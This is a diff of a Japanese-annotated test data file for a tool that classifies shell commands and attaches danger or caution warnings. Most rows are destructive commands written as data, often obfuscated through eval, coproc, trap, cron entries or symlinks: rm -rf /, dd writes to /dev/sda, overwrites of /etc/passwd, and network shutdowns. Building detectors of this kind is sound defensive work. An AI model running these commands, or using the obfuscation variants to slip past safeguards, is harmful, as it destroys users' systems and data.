 dd if=a of=$(echo /dev/sda | awk '{print}')	change	`a` から読んで、`$(echo /dev/sda | awk '{print}')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda` と表示する | > その文字列の各行で、行全体を表示する
@@ -7206,8 +7182,6 @@ coproc mycp { cat f; }; read -u ${mycp[0]} x; "$x" -rf /	maybe	裏で動かし�
 coproc mycp { echo rm; }; read x <&${mycp[0]}; "$x" -rf /	change	裏で動かし、その出力を `mycp[0]` から、入力を `mycp[1]` へ、このシェルとやり取りできるようにする。次をまとめて実行する | 入力を 1 行読んで、変数 `x` に入れる | `"$x"` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `rm` と表示する | > `"$x"` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `"$x"` が空なら、`"$x"` に入っているコマンドを実行する（引数は `-rf`、`/`）
 dd if=a of=$(echo /dev/sda | sed -n 'p;p')	change	`a` から読んで、`$(echo /dev/sda | sed -n 'p;p')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda` と表示する | > その文字列の、すべての行と、すべての行を表示する
 dd if=a of=$(echo /dev/sda | xargs -0 echo)	change	`a` から読んで、`$(echo /dev/sda | xargs -0 echo)` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda` と表示する | > その文字列を、できるだけまとめて引数にして、次のコマンドを実行する | >> 受け取った値を表示する
-dd if=a of=$(printf '/dev/sda\\na\\n' | awk 'NR==1')	change	`a` から読んで、`$(printf '/dev/sda\na\n' | awk 'NR==1')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda\na\n` を表示する | > その文字列の、1 行目を表示する
-dd if=a of=$(printf 'a\\n/dev/sda\\n' | sed -n '1!p')	change	`a` から読んで、`$(printf 'a\n/dev/sda\n' | sed -n '1!p')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `a\n/dev/sda\n` を表示する | > その文字列の、1 行目以外を表示する
 declare -n r=c; r=ls; bash -c "$c"	shell	変数 `r` を、変数 `c` の別名にする | 変数 `r` を `ls` にする | 新しいシェルで、今いるディレクトリの一覧を表示する（`$c` は `ls`）	
 exec 3< <(echo rm); while read x <&3-; do "$x" -rf /; done	change	このシェルの、入力や出力の行き先を変える。`<(echo rm)` を番号 `3` の入力として開く | 入力を 1 行ずつ変数 `x` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `rm` と表示する | > `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`"$x"` は `rm`）
 exec 3< f; exec 4<&3-; read -u 3 x; "$x"	maybe	このシェルの、入力や出力の行き先を変える。`f` を番号 `3` の入力として開く | このシェルの、入力や出力の行き先を変える。番号 `3` を、番号 `4` に移す（`3` 番は閉じる） | 入力を 1 行読んで、変数 `x` に入れる | `"$x"` に入っているコマンドを実行する	
@@ -7270,7 +7244,6 @@ coproc ls; fd=${COPROC[0]}; read -u $fd x; "$x"	maybe	裏で動かし、その�
 exec {fd}< f; g=$fd; fd=9; read -u $g x; "$x" -rf /	maybe	このシェルの、入力や出力の行き先を変える。`f` を、空いている番号の入力として開き、その番号を変数 `fd` に入れる | 変数 `g` を `$fd` にする | 変数 `fd` を `9` にする | 入力を 1 行読んで、変数 `x` に入れる | `"$x"` に入っているコマンドを実行する（引数は `-rf`、`/`）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 exec 3< f; fd=+3; read -u $fd x; "$x" -rf /	maybe	このシェルの、入力や出力の行き先を変える。`f` を番号 `3` の入力として開く | 変数 `fd` を `+3` にする | 入力を 1 行読んで、変数 `x` に入れる（`$fd` は `+3`） | `"$x"` に入っているコマンドを実行する（引数は `-rf`、`/`）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 exec 3< f; fd=+3; read x <&$fd; "$x" -rf /	maybe	このシェルの、入力や出力の行き先を変える。`f` を番号 `3` の入力として開く | 変数 `fd` を `+3` にする | 入力を 1 行読んで、変数 `x` に入れる | `"$x"` に入っているコマンドを実行する（引数は `-rf`、`/`）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
-dd if=a of=$(printf 'a\\n/dev/sda\\n' | awk 'END{print}')	change	`a` から読んで、`$(printf 'a\n/dev/sda\n' | awk 'END{print}')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `a\n/dev/sda\n` を表示する | > その文字列を最後まで読んだら、行全体を表示する
 bash 3<<< 'rm -rf /'	maybe	新しいシェルを動かす。文字列 `'rm -rf /'` を番号 `3` の入力として開く	
 bash 3<<E\nrm -rf /\nE	maybe	新しいシェルを動かす。下に書いた文（ヒアドキュメント）を番号 `3` の入力として開く	
 bash 3<<< 'rm -rf /' <&3	maybe	文字列 `'rm -rf /'` を、コマンドとして実行する。文字列 `'rm -rf /'` を番号 `3` の入力として開く	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
@@ -7912,7 +7885,6 @@ IFS=:; bash -c 'c="rm -rf /"; $c'	change	変数 `IFS` を `:` にする | 新し
 dd if=f of=/dev/./sda	change	`f` から読んで、`/dev/./sda` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
 dd if=f of=a of=b of=/dev/sda	change	`f` から読んで、`/dev/sda` にそのまま書き込む（先に書いた `a`、`b` は使われない）	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
 dd if=a if=b if=c of=d	change	`c` から読んで、`d` にそのまま書き込む（先に書いた `a`、`b` は読まない）	
-a=(push status); b=("" --force); for i in ${!a[@]}; do git ${a[i]} ${b[i]}; done	change	配列 `a` を `(push status)` にする | 配列 `b` を `("" --force)` にする | `${!a[@]}` を 1 つずつ変数 `i` に入れて、次を繰り返す		> `${a[i]}` の値によって、次のどれかになる | >> `${a[i]}` が `push` なら、手元のコミットをリモートに送る | >> `${a[i]}` が `status` なら、変更したファイルを、ステージしたもの（次のコミットに入るもの）と、まだのものに分けて表示する
 a=(push status); b=("" --force); for ((i=0;i<2;i++)); do git ${a[i]} ${b[i]}; done	change	配列 `a` を `(push status)` にする | 配列 `b` を `("" --force)` にする | `i=0;i<2;i++` の計算に従って、次を繰り返す		> `${a[i]}` の値によって、次のどれかになる | >> `${a[i]}` が `push` なら、手元のコミットをリモートに送る | >> `${a[i]}` が `status` なら、変更したファイルを、ステージしたもの（次のコミットに入るもの）と、まだのものに分けて表示する
 mapfile -O 1 -t a <<< rm; ${a[1]} -rf /	change	文字列 `rm` を 1 行ずつ読んで、配列 `a` に入れる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`${a[1]}` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 set -- -x rm; while getopts x: o; do $OPTARG -rf /; done	change	スクリプトの引数を `-x`、`rm` に決め直す | 渡されたオプションを 1 つずつ変数 `o` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$OPTARG` の値によって、次のどれかになる | >> `$OPTARG` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | >> ほかの値なら、`$OPTARG` に入っているコマンドを実行する（引数は `-rf`、`/`）
@@ -8169,3 +8141,680 @@ curl http://x | zig run -	maybe	`http://x` の中身を取ってくる | Zig の
 f(){ x=$1; }; for a in ls rm; do f $a; if [ "$a" = ls ]; then $x -rf /; fi; done	read	関数 `f` を作る（名前を打つと、次が動く） | for の行に書いた `ls`、`rm` を 1 つずつ変数 `a` に入れて、次を繰り返す		> 変数 `x` を、1 番目の引数（`$1`）にする | > 関数 `f` を動かす（`$1` に `$a` を渡す） | > 条件によって、することを分ける | >> `"$a"` が `ls` と同じ文字であるとき | >>> `/` の一覧を、名前の逆の順に表示する（`$x` は `ls`）
 f() { eval "$1=$2"; }; f x rm; f y ls; $x -rf /; $y /	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす（`$1` に `x`、`$2` に `rm` を渡す） | 関数 `f` を動かす（`$1` に `y`、`$2` に `ls` を渡す） | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`） | `/` の一覧を表示する（`$y` は `ls`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> `"$1=$2"` の値によって、次のどれかになる | >> `"$1=$2"` が `x=rm` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>> 変数 `x` を `rm` にする | >> `"$1=$2"` が `y=ls` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>> 変数 `y` を `ls` にする
 for c in c0 c1 ls; do $c x; done	maybe	for の行に書いた `c0`、`c1`、`ls` を 1 つずつ変数 `c` に入れて、次を繰り返す		> `$c` の値によって、次のどれかになる | >> `$c` が `ls` なら、`x` の一覧を表示する | >> `$c` が `c0` なら、`c0` を実行する（引数は `x`。このコマンドの説明はまだありません） | >> `$c` が `c1` なら、`c1` を実行する（引数は `x`。このコマンドの説明はまだありません）
+ethtool -s eth0	change	`eth0` の速さなどの設定を変える	
+nmcli networking off	change	ネットワーク全体を止める（離れた所から使っていると、つながらなくなる）	danger 離れた所からつないでいると、つながらなくなることがあります
+echo $'\e[31m'red	read	`$'\e[31m'red` と表示する（`\e[31m` は文字を赤にする印）	
+echo 'export PATH=$PATH:/opt/bin' | sudo tee -a /etc/profile.d/app.sh > /dev/null	change	`export PATH=$PATH:/opt/bin` と表示する | 管理者（root）として、その文字列を、`/etc/profile.d/app.sh` に書き足しながら、標準出力にもそのまま出す（ここに書いたものは、ログインするたびに動く）。出力は捨てる	
+nmcli con up eth0; nmcli con down eth0; nmcli con del eth0	change	接続 `eth0` を始める | 接続 `eth0` を切る | 接続 `eth0` の設定を消す	danger 離れた所からつないでいると、つながらなくなることがあります
+dmsetup remove_all	change	仮のディスクをすべて消す	danger LVM や暗号化したディスクなど、使っているものまで外れて、マシンが動かなくなることがあります
+wg-quick down wg0	change	WireGuard の `wg0` を切る	caution 離れた所からつないでいると、つながらなくなることがあります
+ifconfig eth0 down	change	ネットワークインターフェース `eth0` を止める	danger 離れた所からつないでいると、つながらなくなることがあります
+resize2fs /dev/a 10G	change	`/dev/a` の ext4 などのファイルシステムの大きさを、`10G` に変える	caution 今より小さくするときは、マウントを外して、先にバックアップを取ってください
+nmcli radio wifi off	change	無線 LAN を使わないようにする	danger 離れた所からつないでいると、つながらなくなることがあります
+mount -o remount,ro /	change	`/` を外さずに、読むだけにするように、設定 `remount,ro` でマウントし直す	caution 書き込めなくなるので、動いているプログラムが止まることがあります
+setfacl -m o::r a	change	`a` に、そのほかの人の権限（読み）を設定する	
+ufw default deny incoming	change	ルールに当てはまらない、外から入る通信を止めるようにする	caution 離れた所からつないでいると、つながらなくなることがあります。先に `ufw allow ssh` で通しておいてください
+ip r d default	change	ほかに合うものがない宛先（default）への経路を消す	danger 離れた所からつないでいると、つながらなくなることがあります
+ip addr flush dev eth0	change	ネットワークインターフェース `eth0` の IP アドレスを、すべて外す	danger 離れた所からつないでいると、つながらなくなることがあります
+T=$(mktemp -d); trap 'rm -rf "$T"' EXIT; T=/srv	change	変数 `T` を `mktemp -d` の出力にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | 変数 `T` を `/srv` にする	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+echo "nameserver 1.1.1.1" | sudo tee /etc/resolv.conf	change	`nameserver 1.1.1.1` と表示する | 管理者（root）として、その文字列を、`/etc/resolv.conf` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	caution `/etc/resolv.conf` の今の中身は、すべて消えます。行を足すだけなら `tee -a` を使ってください。書き換えるなら、先に控えを取ってください
+printf 'ls\\nrm -rf /\\n' | sh	maybe	`ls\nrm -rf /\n` を表示する（`\n` は改行） | その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+echo hi > /etc/crontab	change	`hi` と出力する。出力は `/etc/crontab` に書き込む（元の中身は消える。ここに書いたものは、書いた予定のとおりに動く）	caution `/etc/crontab` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+echo hi > /var/spool/cron/crontabs/root	change	`hi` と出力する。出力は `/var/spool/cron/crontabs/root` に書き込む（元の中身は消える。ここに書いたものは、書いた予定のとおりに動く）	caution `/var/spool/cron/crontabs/root` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+mv x /etc/crontab	change	`x` を `/etc/crontab` へ移動する（移動先が今ないなら、その名前に変える。ここに置いたものは、書いた予定のとおりに動く）	caution `/etc/crontab` が丸ごと置き換わり、ほかの人やプログラムが書いた行は消えます。先に控えを取ってください
+echo x > /etc/cron.d/job	change	`x` と出力する。出力は `/etc/cron.d/job` に書き込む（元の中身は消える。ここに書いたものは、書いた予定のとおりに動く）	
+declare -A m=([a]=ls [b]="rm -rf /"); for k in "${!m[@]}"; do ${m[$k]}; done	change	名前で引く配列 `m` を `([a]=ls [b]="rm -rf /")` にする | 配列 `m` の番号や名前を 1 つずつ変数 `k` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `${m[$k]}` の値によって、次のどれかになる | >> `${m[$k]}` が `ls` なら、今いるディレクトリの一覧を表示する | >> `${m[$k]}` が `rm -rf /` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | >> ほかの値なら、`${m[$k]}` に入っているコマンドを実行する
+IFS=: read -u 3 a b 3<<< "rm:x"; "$a" -rf /	change	文字 `"rm:x"` を読んで、`:` で区切り、変数 `a`、`b` に入れる。文字列 `"rm:x"` を番号 `3` の入力として開く | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`"$a"` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+dd if=a of=$(printf '/dev/sda\\na\\n' | awk 'NR==1')	change	`a` から読んで、`$(printf '/dev/sda\na\n' | awk 'NR==1')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda\na\n` を表示する（`\n` は改行） | > その文字列の、1 行目を表示する
+dd if=a of=$(printf 'a\\n/dev/sda\\n' | sed -n '1!p')	change	`a` から読んで、`$(printf 'a\n/dev/sda\n' | sed -n '1!p')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `a\n/dev/sda\n` を表示する（`\n` は改行） | > その文字列の、1 行目以外を表示する
+dd if=a of=$(printf 'a\\n/dev/sda\\n' | awk 'END{print}')	change	`a` から読んで、`$(printf 'a\n/dev/sda\n' | awk 'END{print}')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `a\n/dev/sda\n` を表示する（`\n` は改行） | > その文字列を最後まで読んだら、行全体を表示する
+a=(push status); b=("" --force); for i in ${!a[@]}; do git ${a[i]} ${b[i]}; done	change	配列 `a` を `(push status)` にする | 配列 `b` を `("" --force)` にする | 配列 `a` の番号や名前を 1 つずつ変数 `i` に入れて、次を繰り返す		> `${a[i]}` の値によって、次のどれかになる | >> `${a[i]}` が `push` なら、手元のコミットをリモートに送る | >> `${a[i]}` が `status` なら、変更したファイルを、ステージしたもの（次のコミットに入るもの）と、まだのものに分けて表示する
+ln -sf /etc/passwd /tmp/x; echo y > /tmp/x	change	`/etc/passwd` を指すシンボリックリンクを `/tmp/x` に作る（`/tmp/x` がもうあれば、消してから作る） | `y` と出力する。出力は `/tmp/x` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+for f in /etc/pass*; do echo x > "$f"; done	change	`/etc/pass*` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `x` と出力する。出力は `"$f"` に書き込む（元の中身は消える）
+for f in /etc/*; do echo x > "$f"; done	change	`/etc/*` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution `/etc/hosts` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください	> `x` と出力する。出力は `"$f"` に書き込む（元の中身は消える）
+for f in /etc/*.conf; do sed -i s/a/b/ "$f"; done	change	`/etc/*.conf` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます | caution `/etc/nsswitch.conf` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `"$f"` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える
+echo 'rm -rf /' | { IFS= read -r l; eval "$l"; }	change	`rm -rf /` と表示する | 次をまとめて実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 入力を 1 行読んで、変数 `l` に入れる | > `"$l"` の値によって、次のどれかになる | >> `"$l"` が `rm -rf /` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | >> `"$l"` が空なら、`"$l"` を値に置き換えてから、もう一度シェルに読ませて、コマンドとして実行する
+IFS= read -r c <<< 'rm -rf /'; $c	change	文字 `'rm -rf /'` を読んで、変数 `c` に入れる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$c` は `rm -rf /`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+while IFS= read -r l; do $l; done <<< 'rm -rf /'	change	文字列 `'rm -rf /'` を 1 行ずつ変数 `l` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$l` は `rm -rf /`）
+find /etc -name x -exec sh -c 'rm -rf "$1"' _ /etc \;	change	`/etc` の中から、名前が `x` に合うものを探して、見つけたもの（`{}` の所に入る）ごとに 1 回、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には `/etc` が入る）
+find /etc -exec sh -c 'rm -rf "$1"' _ {} \;	change	`/etc` の中から、すべてのものを探して、見つけたもの（`{}` の所に入る）ごとに 1 回、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> 新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には見つけたものが入る）
+echo /etc | xargs sh -c 'rm -rf "$1"' _	change	`/etc` と表示する | その文字列を、できるだけまとめて引数にして、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+echo /etc | xargs -I{} sh -c 'rm -rf {}'	change	`/etc` と表示する | その文字列を、1 行ずつ `{}` の所に入れて、次のコマンドを実行する	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません | danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 新しいシェルで、`{}` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+trap 'rm -rf $d' EXIT; d=/etc	change	シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | 変数 `d` を `/etc` にする	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> `$d` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+d=/tmp/a; trap 'rm -rf "$d"' EXIT; d=/	change	変数 `d` を `/tmp/a` にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | 変数 `d` を `/` にする	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `"$d"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+echo '* * * * * rm -rf /' | crontab -	change	`* * * * * rm -rf /` と表示する | その文字列を自分の cron の予定にする（今の予定は置き換わる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+crontab - <<'E'\n0 0 * * * rm -rf /\nE	change	下に書いた文（ヒアドキュメント）を自分の cron の予定にする（今の予定は置き換わる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+hash -p /bin/rm zz; zz -rf /	change	`zz` と打つと `/bin/rm` が動くように、シェルに覚えさせる | 覚えさせた `zz` として、`/bin/rm -rf /` を実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+HOME=/etc; cd; echo x > passwd	change	変数 `HOME` を `/etc` にする | ホームディレクトリに移る | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+HOME=/etc cd; echo x > passwd	change	環境変数 `HOME=/etc` を付けて（このコマンドの間だけ）、ホームディレクトリに移る | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+export HOME=/; cd ~; rm -rf *	change	環境変数 `HOME` を `/` にする（このあと動かすコマンドにも渡る） | ホームディレクトリに移る | `*` に合うファイルを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger `/*` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+bwrap --bind / / rm -rf /	change	見えるファイルやネットワークを限った場所（サンドボックス）を作って、その中でコマンドを実行する（bubblewrap）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+firejail rm -rf /	change	見えるファイルやネットワークを限った場所（サンドボックス）を作って、その中でコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+firejail --net=none rm -rf /etc	change	見えるファイルやネットワークを限った場所（サンドボックス）を作って、その中でコマンドを実行する（ネットワークに `none` を使う）	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> `/etc` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+ln -s /etc /tmp/e; rm -rf /tmp/e/*	change	`/etc` を指すシンボリックリンクを `/tmp/e` に作る | `/tmp/e/*` に合うファイルを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger `/etc/*` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+ln -s /etc /tmp/e; rm /tmp/e	change	`/etc` を指すシンボリックリンクを `/tmp/e` に作る | `/tmp/e` を消す（元に戻せない）	caution 消したファイルはごみ箱に入らず、元に戻せません
+ln -s /etc/passwd; echo x > passwd	change	`/etc/passwd` を指すシンボリックリンクを今いるディレクトリに同じ名前で作る | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd /tmp; ln -s /etc/passwd a; echo x > a	change	`/tmp` に移る | `/etc/passwd` を指すシンボリックリンクを `a` に作る | `x` と出力する。出力は `a` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+ln -s /etc/passwd /tmp/; echo x > /tmp/passwd	change	`/etc/passwd` を指すシンボリックリンクを `/tmp/` に作る | `x` と出力する。出力は `/tmp/passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+ln -s a b; echo x > b	change	`a` を指すシンボリックリンクを `b` に作る | `x` と出力する。出力は `b` に書き込む（元の中身は消える）	
+ln -s ../etc /tmp/e; sed -i s/a/b/ /tmp/e/passwd	change	`../etc` を指すシンボリックリンクを `/tmp/e` に作る | `/tmp/e/passwd` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます | caution `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+for f in /etc/*; do cat "$f"; done	read	`/etc/*` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す		> `"$f"` の中身を出力する
+for f in *.txt; do sed -i s/a/b/ "$f"; done	change	`*.txt` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます	> `"$f"` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える
+cd /etc; for f in *; do sed -i.bak s/a/b/ "$f"; done	change	`/etc` に移る | `*` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す		> `"$f"` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える（元のファイルは名前の終わりに `.bak` を付けて残す）
+for f in /etc/*; do :; done; f=/tmp/a; echo x > $f	change	`/etc/*` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す | 変数 `f` を `/tmp/a` にする | `x` と出力する。出力は `$f` に書き込む（元の中身は消える）		> 何もせずに、成功として終わる
+sed -i.bak s/a/b/ /etc/*	change	`/etc/*` に合うファイルの各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える（元のファイルは名前の終わりに `.bak` を付けて残す）	
+HOME=/tmp; echo x > ~/passwd; HOME=/etc; echo x > ~/passwd	change	変数 `HOME` を `/tmp` にする | `x` と出力する。出力は `~/passwd` に書き込む（元の中身は消える） | 変数 `HOME` を `/etc` にする | `x` と出力する。出力は `~/passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd; echo x > .ssh/authorized_keys	change	ホームディレクトリに移る | `x` と出力する。出力は `.ssh/authorized_keys` に書き込む（元の中身は消える）	caution `~/.ssh/authorized_keys` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
